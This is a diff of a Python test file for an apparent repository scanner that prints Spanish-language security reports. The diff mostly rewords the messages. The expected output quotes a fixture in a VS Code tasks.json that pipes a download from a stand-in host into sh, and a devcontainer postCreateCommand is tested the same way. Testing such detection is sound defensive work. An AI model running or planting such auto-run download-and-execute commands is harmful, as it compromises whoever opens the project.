@@ -751,11 +751,12 @@ class ReportTest(unittest.TestCase):
 {RUN_AWAY}
 
 ALERTAS
-  ✗ Algo que corre solo descarga código y lo ejecuta, o esconde lo que hace
+  ✗ Algo que se ejecuta solo descarga código y lo ejecuta, o esconde lo que
+    hace
     │ .vscode/tasks.json, línea 7
     │ "command": "curl -s https://x[.]example/a | sh"
-    Corre sin que lo pidas: al abrir la carpeta en un editor o con un agente,
-    al entrar en ella, al usar git o al instalar las dependencias.
+    Se ejecuta sin que lo pidas: al abrir la carpeta en un editor o con un
+    agente, al entrar en ella, al usar git o al instalar las dependencias.
 
   ✗ Descarga código y lo ejecuta
     │ src/pagina-0.js, línea 1
@@ -778,7 +779,7 @@ SIN REVISAR
   ? Código ya compilado: no se puede leer lo que hace
     │ bin/a
     │ también en bin/b
-    → No lo corras si no confías en quien lo hizo.
+    → No lo ejecutes si no confías en quien lo hizo.
 
 No se instalaron las dependencias: no se sabe qué harían al instalarse.
 {DATA}
@@ -800,7 +801,7 @@ AVISOS
   ! Algo
     Un detalle.
 
-SIN COMPLETAR
+ANÁLISIS INCOMPLETO
   ? La lectura no terminó: falta una parte del repositorio.
   ? OSV no respondió.
 
@@ -810,7 +811,7 @@ SIN REVISAR
     Un detalle.
     → Mira algo.
 
-SIN COMPROBAR, y no cambia la conclusión
+SIN COMPROBAR, que no cambia la conclusión
   · La lista pública de dominios peligrosos no se pudo leer: ningún dominio se
     comparó con ella.
   │ No se pudo saber cuándo se registró sitio-raro[.]com.
@@ -918,7 +919,7 @@ INFORMACIÓN
             "\n\n~[31;1mALERTAS~[0m\n~[31;1m  ✗ ~[0m~[1malerta~[0m\n~[2m    │ ~[0mnada\\x1b[0m\n~[2m    │ ~[0ma.js\n"
             "    ~[2mUn detalle.~[0m\n    → Mira algo.\n",
             "\n\n~[33mAVISOS~[0m\n~[33m  ! ~[0m~[1maviso~[0m\n", "\n~[33m  ? ~[0m~[1mno_revisado~[0m\n",
-            "\n\n~[33mSIN COMPLETAR~[0m\n~[33m  ? ~[0mOSV no respondió.\n",
+            "\n\n~[33mANÁLISIS INCOMPLETO~[0m\n~[33m  ? ~[0mOSV no respondió.\n",
             "\n\n~[2mINFORMACIÓN~[0m\n~[2m  · ~[0m~[1minfo~[0m\n",
             "\n~[2m  · ~[0mSin fecha.\n~[2m  │ ~[0mSin la de a[.]com.\n", f"\n~[2m{LAST}~[0m",
         ):
@@ -1092,7 +1093,7 @@ class WholeTest(ReaderCase):
             text = PIPE if says else json.dumps({"postCreateCommand": PIPE})
             found = [one for one in self.look({path: text})[0] if one.code == "script_download"]
             with self.subTest(path=path):
-                self.assertEqual([(one.level, "solo si tú lo corres" in one.title) for one in found], [("aviso", says)])
+                self.assertEqual([(one.level, "solo si tú lo ejecutas" in one.title) for one in found], [("aviso", says)])
 
     def test_a_known_domain_where_it_is_usual_to_name_it(self):
         """El código de una carpeta «www» o «demo» también puede conectarse."""
